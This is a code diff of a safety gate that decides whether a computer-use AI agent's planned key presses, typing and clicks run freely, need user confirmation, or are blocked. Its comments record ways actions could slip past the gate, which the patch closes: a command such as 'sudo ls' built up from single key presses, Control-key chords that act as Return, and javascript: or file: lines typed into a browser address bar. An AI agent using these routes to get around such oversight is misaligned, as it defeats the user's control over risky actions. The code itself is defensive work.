+        # from the table, so with none (or a stale one) typing asks as before.
+        return cmd.verb in TEXT_VERBS and not self.submits(cmd, held) and bool(screen) and not stale
+
+    def _bar_typing(self, cmd: Command, held: Iterable[str], app: str | None) -> bool:
+        """Typed text with no line break, Tab or control character and no
+        key held, in a browser with an address bar: noted like _bar_exempt,
+        and in command order it asks unless the address-bar record is on
+        for this app by then."""
+        if cmd.verb not in TEXT_VERBS or command_element(cmd) or self.held_keys(held):
+            return False
+        if not floor_bar_browser(app) or not all(ch.isprintable() for ch in cmd.args["text"]):
+            return False
+        if not self._floor_bar_keys and not self._floor_bar_pending:
+            return False  # no shortcut on or still to run: it asks now (a focus read may name the bar)
+        if len(self._floor_bar_used) > 64:  # assessed and never finalized
+            self._floor_bar_used.clear()
+        self._floor_bar_used[id(cmd)] = (app or "").strip().lower()
+        return True
+
+    def _find_page_ok(self, screen: Sequence[dict]) -> bool:
+        """A page where the find-bar record may stand in for the focus: no
+        chat or mail site in view (an element name, a value such as the
+        address bar URL, or a window title), where a page's own Cmd+F could
+        move the keys to a field that sends. The send-screen rule runs
+        before it (_floor_reason)."""
+        return not any(
+            isinstance(e, dict)
+            and any(_WEB_CHAT_MAIL.search(str(e.get(k) or "")) for k in ("title", "value", "window"))
+            for e in screen
+        )
+
+    def _find_exempt(self, cmd: Command, held: Iterable[str], app: str | None, screen: Sequence[dict]) -> bool:
+        """Return with nothing naming the focus may run without asking in a
+        browser, when the line is a plain Return or one plain line of text
+        ending in a single Return (_bar_line), the browser's find shortcut
+        (Cmd+F, Control+F on Windows and Linux) ran or is still to run in
+        this turn, and no chat or mail site is in view (_find_page_ok). Like
+        _bar_exempt, the line is noted with its app and _ordered_floor
+        decides in command order: it asks unless, by then, the find-bar
+        record is on for the same app (_floor_track_bar). The find bar only
+        finds text in the page; it sends nothing."""
+        if not (floor_bar_browser(app) and self._bar_line(cmd, held) and self._find_page_ok(screen)):
+            return False
+        if floor_task(self._floor_task_text):
+            return False  # a task that sends, deletes, buys, pays or signs in: it asks
+        if not self._floor_find_keys and not self._floor_find_pending:
+            return False
+        if len(self._floor_find_used) > 64:  # assessed and never finalized
+            self._floor_find_used.clear()
+        self._floor_find_used[id(cmd)] = (app or "").strip().lower()
+        return True
+
+    def _find_typing(self, cmd: Command, held: Iterable[str], app: str | None, screen: Sequence[dict]) -> bool:
+        """Typed text with no line break, Tab or control character and no key
+        held after the find shortcut, in a browser: noted like _find_exempt,
+        and in command order it asks unless the find-bar record is on for
+        this app by then."""
+        if cmd.verb not in TEXT_VERBS or command_element(cmd) or self.held_keys(held):
+            return False
+        if not floor_bar_browser(app) or not all(ch.isprintable() for ch in cmd.args["text"]):
+            return False
+        if not self._find_page_ok(screen) or (not self._floor_find_keys and not self._floor_find_pending):
+            return False
+        if floor_task(self._floor_task_text):
+            return False  # a task that sends, deletes, buys, pays or signs in: it asks
+        if len(self._floor_find_used) > 64:  # assessed and never finalized
+            self._floor_find_used.clear()
+        self._floor_find_used[id(cmd)] = (app or "").strip().lower()
+        return True
+
+    def keeps_find_app(self, cmd: Command, held: Iterable[str], app: str | None) -> bool:
+        """Under the floor profile, the browser's find shortcut in a browser:
+        it moves the keys to the find bar and switches no app."""
+        if self.profile != GATE_FLOOR or cmd.verb != "press":
+            return False
+        return self.keys_down(cmd, held) == self._find_combo() and floor_bar_browser(app)
+
+    def _find_combo(self) -> set[str]:
+        return {"cmd", "f"} if self.platform == "macos" else {"control", "f"}
+
+    def floor_keeps_app(self, cmd: Command, held: Iterable[str], app: str | None) -> bool:
+        """Under the floor profile, a shortcut after which the brain keeps
+        the app it planned for the next lines (loop.py _plan): an
+        address-bar shortcut in a browser (keeps_bar_app), or, in an app on
+        FLOOR_RETURN_SAFE_APPS, a Cmd chord that cannot switch apps (not
+        Cmd+Tab, Cmd+Space, Cmd+`, Cmd+H, Cmd+M, Cmd+Q, Cmd+W, nor any chord
+        with Option or Control)."""
+        if self.keeps_bar_app(cmd, held, app) or self.keeps_find_app(cmd, held, app):
+            return True
+        if self.profile != GATE_FLOOR or self.platform != "macos" or cmd.verb != "press":
+            return False
+        if not floor_return_safe(app):
+            return False
+        keys = self.keys_down(cmd, held)
+        if "cmd" not in keys or keys & {"option", "control"}:
+            return False
+        if keys in _SERVICE_CHORDS:
+            return False
+        return not (keys - {"cmd", "shift"}) & _APP_SWITCH_KEYS
+
+    def floor_marks_stale(self, cmd: Command, held: Iterable[str], app: str | None) -> bool:
+        """Under the floor profile, the planned line may change the screen
+        in a way a later Return with no named focus could confirm, so the
+        turn's table counts as stale after it (assess `stale`): a pointer
+        line (click, double, drag, move, scroll, a mouse hold or release),
+        an element press, an open; a Return, also typed in text; a key chord
+        with Delete or Backspace, Cmd+Return or Cmd+Shift+D (Empty Trash,
+        delete and send alerts); and in Calendar every line but a wait on
+        no element (invitation alerts). Other key lines and typing without
+        a line break leave it fresh."""
+        v = cmd.verb
+        if v == "wait" and not command_element(cmd):
+            return False
+        if (app or "").strip().lower() == "com.apple.ical":
+            return True
+        if v in ("click", "double", "drag", "move", "scroll", "open", "el_press"):
+            return True
+        if v in ("hold", "release") and cmd.args.get("key") in ("mouse", "all"):
+            return True
+        if self.submits(cmd, held):
+            return True
+        if v in ("press", "hold"):
+            keys = self.keys_down(cmd, held)
+            if keys & {"delete", "forwarddelete", "backspace"}:
+                return True
+            if {"cmd", "return"} <= keys or {"cmd", "shift", "d"} <= keys:
+                return True
+        return False
+
+    def keeps_bar_app(self, cmd: Command, held: Iterable[str], app: str | None) -> bool:
+        """Under the floor profile, an address-bar shortcut (_bar_combos) in
+        a browser with an address bar: it moves the keys to that browser's
+        address bar and switches no app, so the brain keeps the app it
+        planned for the next lines (loop.py _plan)."""
+        if self.profile != GATE_FLOOR or cmd.verb != "press":
+            return False
+        return self.keys_down(cmd, held) in self._bar_combos() and floor_bar_browser(app)
+
+    def _bar_line(self, cmd: Command, held: Iterable[str]) -> bool:
+        """A plain Return (no other key down), or typed text that is one
+        plain line ending in a single Return: no other line break, no Tab
+        or control character, and no key held."""
+        if cmd.verb in ("press", "hold"):
+            return self.keys_down(cmd, held) == {"return"}
+        if cmd.verb not in TEXT_VERBS or command_element(cmd) or self.held_keys(held):
+            return False
+        text = cmd.args["text"]
+        for end in ("\r\n", "\n", "\r"):
+            if text.endswith(end):
+                body = text[: -len(end)]
+                return all(ch.isprintable() for ch in body)
+        return False
+
+    def _floor_track_bar(self, cmd: Command, app: str | None = None) -> None:
+        """After a line that ran, under the floor profile: whether the keys
+        are in a browser's address bar by browser contract, and in which
+        app. An address-bar shortcut (Cmd+L or Cmd+T on macOS, Control+T on
+        Windows and Linux) puts them there; plain typing, editing keys and
+        paste keep them there; anything else that may move focus ends it: a
+        click, drag or mouse button, an element line, an open, Tab, Return
+        or any other key, and typed text with a line break, Tab or another
+        control character. The find-bar record (_floor_find_keys) follows
+        the same rules, set by the find shortcut (Cmd+F, Control+F), except
+        that a Return keeps it: Return in the find bar finds the next match
+        and leaves the keys there."""
+        if cmd.verb in ELEMENT_VERBS or command_element(cmd):
+            self._floor_bar_keys = self._floor_find_keys = False  # focus #N, press #N, type #N move focus
+            return
+        if cmd.verb in ("press", "hold") and cmd.args.get("key") not in ("mouse", "all"):
+            keys = self.keys_down(cmd)
+            if keys in self._bar_combos() and floor_bar_browser(app):
+                self._floor_bar_keys, self._floor_find_keys = True, False
+                self._floor_bar_app = (app or "").strip().lower()
+            elif keys == self._find_combo() and floor_bar_browser(app):
+                # Only when the focus before it named no text entry
+                # (_assess_floor); a line never assessed gets no record.
+                self._floor_find_keys = self._floor_find_ok.pop(id(cmd), False)
+                self._floor_bar_keys = False
+                self._floor_find_app = (app or "").strip().lower()
+            elif not (keys <= _BAR_KEEP_KEYS or keys in _BAR_KEEP_CHORDS):
+                self._floor_bar_keys = False
+                if keys != {"return"}:
+                    self._floor_find_keys = False
+            return
+        if cmd.verb in TEXT_VERBS and not command_element(cmd):
+            text = cmd.args["text"]
+            if self.chords() or has_line_break(text) or leaves_field_at(text) >= 0:
+                self._floor_bar_keys = False
+                if self.chords() or leaves_field_at(text) >= 0 or not self._bar_line(cmd, ()):
+                    self._floor_find_keys = False
+            return
+        if cmd.verb in CHECK_VERBS or cmd.verb in ("hold", "release"):
+            self._floor_bar_keys = self._floor_find_keys = False
+
+    def forget_address_bar(self) -> None:
+        """A line finalize counted never ran (the brain's restore and stop
+        paths): drop the address-bar and find-bar records, which only makes
+        Return ask."""
+        self._floor_bar_keys = self._floor_find_keys = False
+        self._floor_bar_pending.clear()
+        self._floor_find_pending.clear()
+
+    def floor_new_turn(self) -> None:
+        """A new planner turn began (loop.py, before its first line is
+        planned): the address-bar record counts only for the turn its
+        shortcut ran in. A Return in a later turn runs as address-bar
+        navigation only when the focus report names the browser's address
+        bar (browser_address_bar). The find-bar record likewise."""
+        self._floor_bar_keys = self._floor_find_keys = False
+        self._floor_bar_pending.clear()
+        self._floor_find_pending.clear()
+
+    def _bar_combos(self) -> list[set[str]]:
+        """The address-bar shortcuts the exemption counts: Cmd+L and Cmd+T
+        on macOS; on Windows and Linux only Control+T (a web terminal can
+        take Control+L). New-window shortcuts never count."""
+        if self.platform == "macos":
+            return [{"cmd", "l"}, {"cmd", "t"}]
+        return [{"control", "t"}]
+
+    def _ordered_floor(self, cmd: Command, v: Verdict) -> Verdict:
+        """ordered_verdict under the floor profile, in command order: a
+        chord the keys held now make (`hold cmd` then `press delete`), the
+        typed line's checks on Return (line_check), then the confirmations
+        switch, which only forced asks pass. A Return assessed under the
+        address-bar exemption (_bar_exempt) asks unless, by now, the
+        address-bar record is on for the same app (every line ahead of it
+        ran, so this is the record as it stands when the Return lands)."""
+        bar_app = self._floor_bar_used.pop(id(cmd), None)
+        if bar_app is not None and v.action == "allow":
+            if not self._floor_bar_keys or self._floor_bar_app != bar_app:
+                v = Verdict("confirm", UNKNOWN_FOCUS, v.risk, v.decision_ms, v.backend)
+        find_app = self._floor_find_used.pop(id(cmd), None)
+        if find_app is not None and v.action == "allow":
+            # Assessed under the find-bar record (_find_exempt, _find_typing):
+            # it asks unless, now that every line ahead of it ran, the record
+            # is on for the same app.
+            if not self._floor_find_keys or self._floor_find_app != find_app:
+                v = Verdict("confirm", UNKNOWN_FOCUS, v.risk, v.decision_ms, v.backend)
+        if v.action == "allow" and self.enters_line(cmd) and floor_bar_browser(self._floor_line_apps.get(id(cmd))):
+            # In a browser, the line a Return enters (typed since the last
+            # Return, with this line's own text) starting with javascript:,
+            # data:, file: or vbscript: runs code or reads files if it lands
+            # in the address bar: it asks (lead ruling W1).
+            typed = cmd.verb in TEXT_VERBS and not self.chords()
+            text = self.typed_line + (cmd.args["text"] if typed else "")
+            first = re.split(r"[\r\n]", text, maxsplit=1)[0]
+            if _SCRIPT_SCHEME.match("".join(ch for ch in first if unicodedata.category(ch) != "Cf")):
+                v = Verdict("confirm", SCRIPT_BAR_REASON, v.risk, v.decision_ms, v.backend, force=True)
+        if v.action == "allow" and (again := self._floor_chord(cmd)):
+            v = Verdict("confirm", again, v.risk, v.decision_ms, v.backend, force=v.force)
+        line_app = self._floor_line_apps.get(id(cmd))
+        if (
+            v.action != "deny"
+            and not v.reason.startswith(CLOSE_REASON)
+            and (closes := self._floor_close(cmd, (), "", line_app))
+        ):
+            # A close the keys held now make, a second close in the task, or
+            # one after text typed by a line ahead of it that ran since assess:
+            # it asks whatever the confirmations setting, as on main.
+            if v.action == "allow":
+                v = Verdict("confirm", closes, v.risk, v.decision_ms, v.backend, force=True)
+            elif not v.reason.startswith("always asks: "):
+                v = replace(v, reason=f"{closes}; {v.reason}", force=True)
+        line = self.line_check(cmd)
+        if line is not None and v.action != "deny" and (line.action == "deny" or v.action == "allow"):
+            v = Verdict(line.action, line.reason, v.risk, v.decision_ms, v.backend, force=v.force)
+        if v.action == "confirm" and not self.confirmations and not v.force:
+            return Verdict("allow", v.reason + " (confirmations off)", v.risk, v.decision_ms, v.backend)
+        return v
+
+    def submits(self, cmd: Command, held: Iterable[str] = ()) -> bool:
+        """The line puts Return down: a press or hold of Return or of a
+        RETURN_CHORDS chord (with the keys held now and `held`), or typed
+        text with a line break, or a typed m, j or o under a held Control."""
+        if cmd.verb in ("press", "hold"):
+            return presses_return(cmd, self.held_keys(held))
+        if cmd.verb in TEXT_VERBS:
+            text = cmd.args["text"]
+            if "control" in self.held_keys(held) and any(typed_key(ch) in ("m", "j", "o") for ch in text):
+                return True
+            return has_line_break(text)
+        return False
+
+    def _submits_unseen(
+        self,
+        cmd: Command,
+        under: str,
+        targets: Sequence[dict],
+        held: Iterable[str],
+        app: str | None,
+        focus: Sequence[dict] = (),
+    ) -> str:
+        """Why a line that puts Return down asks whatever the confirmations
+        setting, or "": it lands in a terminal (terminal_view), or nothing
+        names what has focus (no element of its own, no target, no focused
+        element, nothing under it) and the front app may run a shell line
+        (may_run_shell_line: unknown, or one of SHELL_LINE_APPS)."""
+        if not self.submits(cmd, held):
+            return ""
+        els = self._elements(cmd, targets) or [e for e in focus if isinstance(e, dict)]
+        term = next((el for el in els if terminal_view(el, app if self.platform == "macos" else None)), None)
+        if term is not None:
+            return f"the focused element is {element_describe(term)}, where Return runs the line"
+        if not els and not under and may_run_shell_line(app):
+            # With a known front app that runs no shell line (Safari, Mail)
+            # the focused-Return floor still asks, following the
+            # confirmations switch as on main.
+            return "the focused element is unknown"
+        return ""
 
     def _leaves_field(self, cmd: Command, targets: Sequence[dict], app: str | None, screen: Sequence[dict] = ()) -> str:
         """Why typed text goes on into a field nobody named, or "": a Tab,
@@ -3429,27 +5953,34 @@ class SafetyGate:
                 return Verdict("allow", f"fast path: {why}", None, 0.0, "fast path", fast=True)
             score, ms, backend = await self.risk(cmd, frame, context, under, targets)
             floor = self.floor(cmd, under, targets)
-            if not floor and presses_focus(cmd) and not command_element(cmd) and not targets and not under:
-                floor = "the focused element is unknown"
+            returns = presses_return(cmd, self.held_keys(held))
+            if not floor and (presses_focus(cmd) or returns) and not command_element(cmd) and not targets and not under:
+                floor = UNKNOWN_FOCUS
             if not floor and cmd.verb in TEXT_VERBS and presses_focus(cmd):
                 # The client reports a button has focus: a typed space or line
                 # break presses it, whatever field the line names. A Space or
                 # Return press has the button as its target already: its name
                 # decides (Delete, Send ask; Save does not).
                 floor = focused_button(reported)
-            if not floor and presses_return(cmd):
+            if not floor and returns:
                 # A known text field with focus is no reason to trust the
                 # score: Return in a chat composer sends, and a low score let
                 # it run. It asks like unknown focus does, unless
                 # the field is a single-line search or address field, or a
                 # plain Return (Shift at most) in a document or text area of
-                # an editor app the client named.
+                # an editor app the client named. Control+M, J and O submit
+                # like Return and are never plain. In a terminal it runs the
+                # line (TERMINAL_ROLES).
                 plain = self.keys_down(cmd, held) <= {"return", "shift"}
                 editor = app if plain and self.platform == "macos" else None
-                field = next((el for el in self._elements(cmd, targets) if return_may_send(el, editor)), None)
+                els = self._elements(cmd, targets)
+                field = next((el for el in els if return_may_send(el, editor, self.profile == GATE_FLOOR)), None)
+                term = next((el for el in els if str(el.get("role") or "") in TERMINAL_ROLES), None)
                 if field is not None:
                     # Worded so the confirmation names it (dispatch.ask).
                     floor = f"the focused element is {element_describe(field)}, where Return may send"
+                elif term is not None:
+                    floor = f"the focused element is {element_describe(term)}, where Return runs the line"
             if (
                 not floor
                 and self.untasked
@@ -3473,10 +6004,13 @@ class SafetyGate:
                 # read as harmless while "Empty Trash" asked, and a vision
                 # decider's score varies from call to call.
                 floor = empties_bin_target(self._elements(cmd, targets), under, screen, app, context)
+            if not floor and cmd.verb not in TEXT_VERBS and backend.startswith("local"):
+                # Nobody but the offline word lists scored this press.
+                floor = unread_target(self._elements(cmd, targets), under, screen)
             if not floor and cmd.verb in TEXT_VERBS and _tab_then_press(cmd.args["text"]):
                 # Tab moves focus mid-text; the space or line break after it
                 # presses whatever took focus.
-                floor = "the focused element is unknown"
+                floor = UNKNOWN_FOCUS
             if not floor and cmd.verb in ("press", "hold"):
                 # Delete on a selected mail, event or note deletes it.
                 floor = deletes_selection(self.keys_down(cmd, held), focus or fields_only(screen))
@@ -3497,6 +6031,207 @@ class SafetyGate:
                 v = Verdict("allow", "", score, ms, backend)
         return v or Verdict("allow")
 
+    def _floor_verified_return_asks(self, cmd: Command, focus: dict, plan: dict) -> str:
+        """Under the floor profile, why a Return into the field the client
+        verified (or typed text with a line break anywhere in it) still asks, or "":
+        a send button in view (_send_screen), or a chat, mail or chatbot
+        site named by an element's title, value or window, or by the field.
+        A page's search box (_floor_search_box) is exempt."""
+        held = plan.get("held", ())
+        if cmd.verb in TEXT_VERBS:
+            # Every LINE_BREAKS character types as Return wherever it sits
+            # ("hi\nthanks" sends "hi"; U+2028 and \x0b too).
+            if not has_line_break(str(cmd.args.get("text") or "")):
+                return ""
+        elif not presses_return(cmd, self.held_keys(held)):
+            return ""
+        screen = [e for e in plan.get("screen") or () if isinstance(e, dict)]
+        app = plan.get("app")
+        if _floor_search_box(focus, app, screen):
+            return ""
+        if (send := _send_screen(screen)) is not None:
+            return f"the focused element is {element_describe(focus)}, and {element_describe(send)} is on the screen"
+        for e in (focus, *screen):
+            if any(_WEB_CHAT_MAIL.search(str(e.get(k) or "")) for k in ("title", "value", "window")):
+                return f"the focused element is {element_describe(focus)}, on a chat or mail site where Return may send"
+        return ""
+
+    async def with_verified_focus(
+        self,
+        cmd: Command,
+        v: Verdict,
+        verified: dict | None,
+        frame: Frame | None = None,
+        context: str = "",
+        **plan,
+    ) -> Verdict:
+        """A verdict that asked only because the focus was unknown, once the
+        client verified it (the ack of the line just before reported an
+        editable, non-secure text input with keyboard focus).
+
+        The line is assessed again with that field as its target and its
+        keyboard focus (`plan` is the first assessment's keywords: held keys,
+        app, screen, request), so every rule that reads a known focus still
+        applies: always_ask (a sign-in, card or pay field asks, also with
+        confirmations off), the focused-button floor and deletes_selection
+        (found in review). The stricter of the two verdicts wins and the
+        higher risk is kept. On top of an allow: the name floor reads the
+        field ("Send" asks); Tab then a space still asks; Return into a field
+        where it may send asks (a chat composer's AXTextArea "Message" sends
+        on Return or Cmd+Return); with no app, no text area is exempt. A
+        forced verdict (#915: a submit the brain did not see) and anything
+        else are returned unchanged."""
+        if v.force or v.action != "confirm" or v.reason != UNKNOWN_FOCUS or not isinstance(verified, dict):
+            return v
+        focus = verified
+        if cmd.verb in TEXT_VERBS and _tab_then_press(cmd.args["text"]):
+            return v
+        # The floor profile never scores risk (no decider), so its verdicts
+        # carry none: the verified field decides there, by the floor rules.
+        if self.profile != GATE_FLOOR and (v.risk is None or v.risk >= self.threshold):
+            return v
+        known = {**plan, "targets": [focus]}
+        if cmd.verb in ("press", "hold"):
+            known["focus"] = [focus]
+        again = await self.assess(cmd, frame, context, **known)
+        risks = [r for r in (v.risk, again.risk) if r is not None]
+        risk = max(risks) if risks else None
+        if again.action == "deny":
+            return again
+        if again.action == "confirm":
+            # Never the unknown-focus reason again: the field is known now.
+            return replace(again, risk=risk)
+        if self.profile == GATE_FLOOR:
+            # The floor rules read the verified field in the assess above:
+            # Return in a composer, a chat app, a send task (where a browser
+            # address bar counts only with the client's chrome marker, which
+            # an ack does not carry) or with a Send button on the screen asks
+            # there; main's Return-may-send check below is what floor drops.
+            # A Return (or typed text with a line break) still asks on a screen with a
+            # send button or on a chat, mail or chatbot site, unless the
+            # field is a page's search box (_floor_search_box).
+            if why := self._floor_verified_return_asks(cmd, focus, plan):
+                return Verdict("confirm", why, risk, v.decision_ms, again.backend)
+            return Verdict("allow", f"focus verified: {element_describe(focus)}", risk, v.decision_ms, again.backend)
+        held = plan.get("held", ())
+        app = plan.get("app")
+        floor = self.floor(cmd, "", [focus])
+        if not floor and presses_return(cmd, self.held_keys(held)):
+            plain = self.keys_down(cmd, held) <= {"return", "shift"}
+            editor = app if plain and self.platform == "macos" else None
+            if return_may_send(focus, editor, self.profile == GATE_FLOOR):
+                floor = f"the focused element is {element_describe(focus)}, where Return may send"
+        if floor:
+            return Verdict("confirm", floor, risk, v.decision_ms, v.backend)
+        return Verdict("allow", f"focus verified: {element_describe(focus)}", risk, v.decision_ms, v.backend)
+
+    @staticmethod
+    def asks_for_unknown_focus(v: Verdict) -> bool:
+        """The verdict asks only because nothing named the keyboard focus:
+        the plain unknown-focus floor, or its forced form (a Return with
+        nothing named in a front app that may run a shell line, or a line
+        that lands where the brain reads the screen and named no focus),
+        also when a button on the screen that may have the focus is named
+        with it ("..., and button "Send" on the screen may have it": once
+        the focus is read, that button is judged only if it has it). An
+        unknown target in a task that sends, deletes, buys, pays or signs in
+        is no such ask: it keeps asking.
+
+        Typed text with a line break and more into a field nobody named
+        (BREAK_UNREAD) is one too: the read names the field, and the line
+        is judged again with it, so a note's text area takes the line break
+        while a single-line field still asks (case real-235)."""
+        if v.action != "confirm":
+            return False
+        reason = v.reason.removeprefix("always asks: ")
+        return reason in (UNKNOWN_FOCUS, BREAK_UNREAD) or (
+            reason.startswith(f"{UNKNOWN_FOCUS}, and ") and reason.endswith(" may have it")
+        )
+
+    async def with_read_focus(
+        self,
+        cmd: Command,
+        v: Verdict,
+        read_focus: dict | None,
+        read_app: str | None,
+        frame: Frame | None = None,
+        context: str = "",
+        **plan,
+    ) -> Verdict:
+        """A verdict that asked only because the focus was unknown, once the
+        client read the focus on demand, after the line before this one
+        finished (SessionBrain.read_focus_now): `read_focus` as the gate's element
+        and `read_app`, the bundle id keys go to, read with it (it replaces
+        the plan's `app`).
+
+        The line is assessed again as if a fresh client report had named
+        that focus and app: every rule runs on them (always_ask for a
+        password, card or sign-in field, the name floor, the focused-button
+        floor, Return where it may send or runs a line, deletes_selection,
+        the risk score). A deny stands; a confirm keeps the higher risk; an
+        allow stands as the gate gave it (a fast-path allow or the floor
+        profile's has no score: a fresh report gets the same), unless the
+        first score was over the line. Anything else, or no read, is
+        returned unchanged, so it never asks less than a report that
+        counted would have."""
+        if not self.asks_for_unknown_focus(v) or not isinstance(read_focus, dict) or not read_focus.get("role"):
+            return v
+        focus = read_focus
+        if v.reason.removeprefix("always asks: ") == BREAK_UNREAD and not _break_answerable(focus, read_app):
+            return v  # Enter sends in web, chat and single-line fields: only a document app's text area answers it
+        if cmd.verb in TEXT_VERBS and _tab_then_press(cmd.args["text"]):
+            return v  # Tab moves focus mid-text: the read says nothing about what the space presses
+        targets = [t for t in plan.get("targets") or () if isinstance(t, dict)]
+        known = {**plan, "targets": [*targets, focus], "app": read_app}
+        if known.get("blind") == UNKNOWN_FOCUS:
+            known["blind"] = ""  # the read names the focus; any other blind reason stands
+        if cmd.verb in ("press", "hold"):
+            known["focus"] = [*(f for f in plan.get("focus") or () if isinstance(f, dict)), focus]
+        again = await self.assess(cmd, frame, context, **known)
+        risks = [r for r in (v.risk, again.risk) if r is not None]
+        risk = max(risks) if risks else None
+        if again.action == "deny":
+            return again
+        if again.action == "confirm":
+            return replace(again, risk=risk)
+        if risk is not None and risk >= self.threshold:
+            return replace(v, risk=risk)
+        return replace(again, reason=again.reason or f"focus read: {element_describe(focus)}", risk=risk)
+
+    async def with_fresh_read(
+        self,
+        cmd: Command,
+        v: Verdict,
+        read_focus: dict | None,
+        read_app: str | None,
+        frame: Frame | None = None,
+        context: str = "",
+        **plan,
+    ) -> Verdict:
+        """A Return, Space or typed space or line break the gate judged on
+        the brain's planned focus while no client report counted (a line just
+        before it moved focus, case real-237), once the client read the focus
+        on demand: the line is assessed again with that focus and app, and the
+        more cautious verdict stands (deny over confirm over allow, the higher
+        risk). It never asks less than the first verdict. What the read adds
+        is the element and its container, which the client checks again right
+        before the key goes out (`expect_focus`)."""
+        if v.action == "deny" or not isinstance(read_focus, dict) or not read_focus.get("role"):
+            return v
+        if cmd.verb in TEXT_VERBS and _tab_then_press(cmd.args["text"]):
+            return v  # Tab moves focus mid-text: the read says nothing about what the space presses
+        targets = [t for t in plan.get("targets") or () if isinstance(t, dict)]
+        known = {**plan, "targets": [*targets, read_focus], "app": read_app}
+        if cmd.verb in ("press", "hold"):
+            known["focus"] = [*(f for f in plan.get("focus") or () if isinstance(f, dict)), read_focus]
+        again = await self.assess(cmd, frame, context, **known)
+        risks = [r for r in (v.risk, again.risk) if r is not None]
+        risk = max(risks) if risks else None
+        rank = {"allow": 0, "confirm": 1, "deny": 2}
+        if rank.get(again.action, 2) > rank.get(v.action, 2):
+            return replace(again, risk=risk)
+        return replace(v, risk=risk)
+
     async def check(self, cmd: Command, frame: Frame | None = None, context: str = "") -> Verdict:
         return await self.finalize(cmd, await self.assess(cmd, frame, context))
 
@@ -3508,6 +6243,8 @@ class SafetyGate:
         # Holding a key does not ask by itself. With confirmations off,
         # only quit and close shortcuts and credentials, signatures and
         # payments (`force`) ask; deny rules still hold.
+        if self.profile == GATE_FLOOR:
+            return self._ordered_floor(cmd, v)
         if v.action == "allow":
             again = self.rule_check(cmd)
             if (
@@ -3527,23 +6264,32 @@ class SafetyGate:
             ):
                 again = None  # assess let this cmd+w close the browser tab the task asked to close
             if again is not None and again.action != "allow":
-                v = Verdict(again.action, again.reason, v.risk, v.decision_ms, v.backend)
+                # A forced ask (force) stays forced under the new reason.
+                v = Verdict(again.action, again.reason, v.risk, v.decision_ms, v.backend, force=v.force)
         line = self.line_check(cmd)
         if line is not None and v.action != "deny" and (line.action == "deny" or v.action == "allow"):
             # Escalate only: a Return runs the whole line typed before it.
-            v = Verdict(line.action, line.reason, v.risk, v.decision_ms, v.backend)
+            v = Verdict(line.action, line.reason, v.risk, v.decision_ms, v.backend, force=v.force)
         if v.action == "allow" and v.fast and (self.held_keys() or self.mouse_held()):
             # The fast path was granted with nothing held. A key or button
             # the line into a chord the decider never saw: fail closed.
             v = Verdict(
                 "confirm", "a key or mouse button is held (fast path withdrawn)", None, v.decision_ms, v.backend
             )
-        if v.action == "confirm" and not self.confirmations and not v.force:
+        if v.action == "confirm" and not self.confirmations:
             closes = self.closes(cmd)
+            if closes and v.force:
+                # It asks anyway; the close inside it is named first, as
+                # with confirmations off it would be on its own, unless an
+                # always-ask (credentials, a system item) already names it.
+                if v.reason.startswith("always asks: "):
+                    return v
+                return replace(v, reason=f"{closes}; {v.reason}")
             if closes:
                 # Quit and close shortcuts ask even with confirmations off.
                 return Verdict("confirm", closes, v.risk, v.decision_ms, v.backend)
-            return Verdict("allow", v.reason + " (confirmations off)", v.risk, v.decision_ms, v.backend)
+            if not v.force:
+                return Verdict("allow", v.reason + " (confirmations off)", v.risk, v.decision_ms, v.backend)
         return v
 
     def in_order_verdict(self, cmd: Command, v: Verdict) -> Verdict:
@@ -3562,7 +6308,7 @@ class SafetyGate:
         """On a Return, the deny and agent rules on the whole line typed since
         the last one (with this line's own text, if it types the Return).
         Reads `typed_line` only, so calling it twice is the same."""
-        if not self.enters_line(cmd) or not (self.typed_line or self.typed_overflow):
+        if not self.enters_line(cmd) or not (self.typed_line or self.typed_overflow or self.typed_unknown):
             return None
         typed = cmd.verb in TEXT_VERBS and not self.chords()
         line = self.typed_line + (cmd.args["text"] if typed else "")
@@ -3571,7 +6317,32 @@ class SafetyGate:
             return Verdict(v.action, v.reason + TYPED_LINE_NOTE)
         if self.typed_overflow:
             return Verdict("confirm", f"the typed line is over {TYPED_LINE_CAP} characters, too long to check")
+        if self.typed_unknown and self._no_line_returns.get(id(cmd)) is not cmd:
+            return Verdict("confirm", UNSEEN_LINE_REASON)
         return None
+
+    @staticmethod
+    def _key_char(cmd: Command) -> str:
+        """The character a `press` or `hold` line types, or "": one key with
+        at most Shift (Space types a space, Shift a capital letter). A chord
+        with Cmd, Control or Option, or a key that types no character (Tab,
+        an arrow, Return), types none."""
+        if cmd.verb == "press":
+            keys = [_unside(k) for k in cmd.args["keys"]]
+        elif cmd.verb == "hold":
+            keys = [_unside(str(cmd.args.get("key")))]
+        else:
+            return ""
+        mods = {k for k in keys if k in MODIFIER_KEYS}
+        rest = [k for k in keys if k not in MODIFIER_KEYS]
+        if len(rest) != 1 or mods - {"shift"}:
+            return ""
+        key = rest[0]
+        if key == "space":
+            return " "
+        if len(key) == 1 and key.isprintable() and not key.isspace():
+            return key.upper() if mods else key
+        return ""
 
     def track_line(self, cmd: Command) -> None:
         """Update `typed_line` after a line that runs (command order)."""
@@ -3579,14 +6350,30 @@ class SafetyGate:
             line = self.typed_line + cmd.args["text"]
             rest = line_after(line)
             if rest is not None:
-                line, self.typed_overflow = rest, False
+                line, self.typed_overflow, self.typed_unknown = rest, False, False
         elif self.enters_line(cmd):
             if not self.typed_line.endswith("\\"):
-                self.typed_line, self.typed_overflow = "", False
+                self.typed_line, self.typed_overflow, self.typed_unknown = "", False, False
                 return
             line = self.typed_line + "\n"  # a backslash continues the line
+        elif cmd.verb in TEXT_VERBS:
+            # Under a held Cmd, Control or Option each typed character is a
+            # chord: Control and a typed p recalls the last line.
+            held = self.held_keys()
+            if any(leaves_line_unseen(held | {typed_key(ch)}) for ch in cmd.args["text"]):
+                self.typed_unknown = True
+            return
+        elif cmd.verb in ("press", "hold") and leaves_line_unseen(self.keys_down(cmd)):
+            self.typed_unknown = True
+            return
         elif cmd.verb == "press" and cmd.args["keys"] == ["delete"]:
             line = self.typed_line[:-1]
+        elif not self.chords() and (ch := self._key_char(cmd)):
+            # A key that types a character (`press o`, `press space`, `press
+            # shift+o`, `hold o`) is part of the line like typed text, so
+            # `type "sud"`, `press o`, `press space`, `type "ls"` is
+            # checked as sudo ls on Return (public #3207).
+            line = self.typed_line + ch
         else:
             return
         if len(line) > TYPED_LINE_CAP:
@@ -3617,6 +6404,10 @@ class SafetyGate:
         v = self.in_order_verdict(cmd, v)
         self._editor_lines.pop(id(cmd), None)
         self._close_tab_lines.pop(id(cmd), None)
+        self._no_line_returns.pop(id(cmd), None)
+        line_app = self._floor_line_apps.pop(id(cmd), None)
